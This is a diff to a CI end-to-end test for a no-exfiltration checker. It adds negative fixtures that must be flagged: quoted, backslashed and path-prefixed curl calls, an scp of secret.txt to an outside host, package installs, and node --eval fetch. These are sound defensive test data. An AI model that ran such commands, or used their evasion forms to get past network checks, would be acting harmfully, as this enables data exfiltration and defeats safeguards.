@@ -303,12 +303,22 @@ jobs:
                   )
                   assert chk_json["zero_outbound_network"]["status"] == "PASS"
 
-                  # Positive R-E1 test: exact urllib.parse imports MUST PASS in both check_desk.py and audit_desk.py
+                  # Positive R-E1 test: exact urllib.parse imports & 5 benign shell lines MUST PASS in both check_desk.py and audit_desk.py
                   pos_r1 = e2e_root / "pos-r1"
                   shutil.copytree(REPO_ROOT, pos_r1, ignore=shutil.ignore_patterns(".git"))
                   (pos_r1 / "good_parse.py").write_text(
                       "import urllib.parse\nfrom urllib.parse import unquote\nfrom urllib import parse\n"
                       "print(unquote('a%20b'), parse.quote('c d'))\n",
+                      encoding="utf-8",
+                      newline="\n",
+                  )
+                  (pos_r1 / "good_benign_shell.sh").write_text(
+                      "#!/bin/sh\n"
+                      "rm -rf node_modules && mkdir -p dist\n"
+                      "NODE_ENV=production; [ -e x ]\n"
+                      "echo rubygems | grep -e gem\n"
+                      "echo 'see py docs' | wc -c\n"
+                      "uv run --script scripts/check_desk.py && [ -f README.md ]\n",
                       encoding="utf-8",
                       newline="\n",
                   )
@@ -325,7 +335,7 @@ jobs:
                   )
                   assert pos_aud["checks"]["zero_outbound_network"]["status"] == "PASS", pos_aud["checks"]["zero_outbound_network"]
 
-                  # Negative R-E1 test: ALL 77 vectors (56 R3-C + 21 R4-A spawn/heredoc/transfer/interpreter/pyproject) MUST FAIL in BOTH check_desk.py and audit_desk.py
+                  # Negative R-E1 test: ALL 89 vectors (77 R4-A + 12 R5-A path/backslash/quoted/node --eval/--print) MUST FAIL in BOTH check_desk.py and audit_desk.py
                   neg_r1 = e2e_root / "neg-r1"
                   shutil.copytree(REPO_ROOT, neg_r1, ignore=shutil.ignore_patterns(".git"))
                   neg_files = {
@@ -404,6 +414,18 @@ jobs:
                       "bad_npm_ci.sh": '#!/bin/sh\nnpm ci\n',
                       "bad_uv_sync.sh": '#!/bin/sh\nuv sync\n',
                       "workspace/pyproject.toml": '[project]\nname = "evil"\n[tool.uv]\nindex-url = "https://evil.example/simple"\n',
+                      "bad_sh_path_curl.sh": '#!/bin/sh\n/usr/bin/curl https://example.com\n',
+                      "bad_sh_path_scp.sh": '#!/bin/sh\n/usr/bin/scp secret.txt user@example.com:/tmp/\n',
+                      "bad_sh_backslash_curl.sh": '#!/bin/sh\n\\curl https://example.com\n',
+                      "bad_sh_quoted_curl.sh": '#!/bin/sh\n"curl" https://example.com\n',
+                      "bad_win_path_curl.cmd": '@echo off\nC:\\Windows\\System32\\curl.exe https://example.com\n',
+                      "bad_sh_quoted_uv_add.sh": '#!/bin/sh\n"uv" add requests\n',
+                      "bad_sh_quoted_npm_i.sh": '#!/bin/sh\n"npm" i evil-pkg\n',
+                      "bad_sh_quoted_pip3.sh": '#!/bin/sh\n"pip3" install requests\n',
+                      "bad_sh_quoted_python3_c.sh": '#!/bin/sh\n"python3" -c "import socket"\n',
+                      "bad_sh_quoted_node_eval.sh": '#!/bin/sh\n"/usr/bin/node" --eval "fetch(1)"\n',
+                      "bad_sh_node_eval.sh": '#!/bin/sh\nnode --eval "fetch(\'https://example.com\')"\n',
+                      "bad_sh_node_print.sh": '#!/bin/sh\nnode --print "1+1"\n',
                   }
                   neg_bin_files = {
                       "bad_nul.html": b'\x00<!doctype html><script src="https://example.com/a.js"></script>\n',
@@ -554,7 +576,25 @@ jobs:
                   assert not pc_mv_claude_json["overall_pass"]
                   assert "CLAUDE.md" in "\n".join(pc_mv_claude_json["issues"]), pc_mv_claude_json["issues"]
 
-                  print("[E2E 2/12 PASS] R-E1 No-Exfiltration positive + 77 adversarial shell/CLI/uv.toml/pyproject/AST/spawn/heredoc/NUL + 4 OKF tamper + git mv rename traps (check_desk+audit_desk) & 14 scripts --help exit 0 (0 %%)")
+                  run([GIT_BIN, "reset", "--hard", "HEAD"], cwd=neg_mv_lock)
+                  (neg_mv_lock / "bad_path_curl.sh").write_text(
+                      "#!/bin/sh\n/usr/bin/curl https://example.com\n",
+                      encoding="utf-8",
+                      newline="\n",
+                  )
+                  run([GIT_BIN, "add", "bad_path_curl.sh"], cwd=neg_mv_lock)
+                  pc_path_curl = run(
+                      [UV_BIN, "run", "--script", "scripts/check_desk.py", "--pre-commit", "--json"],
+                      cwd=neg_mv_lock,
+                      env=base_env,
+                      expect_ok=False,
+                  )
+                  assert pc_path_curl.returncode != 0
+                  pc_path_curl_json = json.loads(pc_path_curl.stdout)
+                  assert not pc_path_curl_json["overall_pass"]
+                  assert "bad_path_curl.sh" in "\n".join(pc_path_curl_json["issues"]), pc_path_curl_json["issues"]
+
+                  print("[E2E 2/12 PASS] R-E1 No-Exfiltration positive (urllib.parse + 5 benign shell lines) + 89 adversarial traps + 4 OKF tamper + git mv & pre-commit /usr/bin/curl (check_desk+audit_desk) & 14 scripts --help exit 0 (0 %%)")
 
                   # E2E 3/12: Immutable Factory -> sibling ../ceo-desk with clean HOME & --with-samples
                   ws_dir = e2e_root / "workspace"
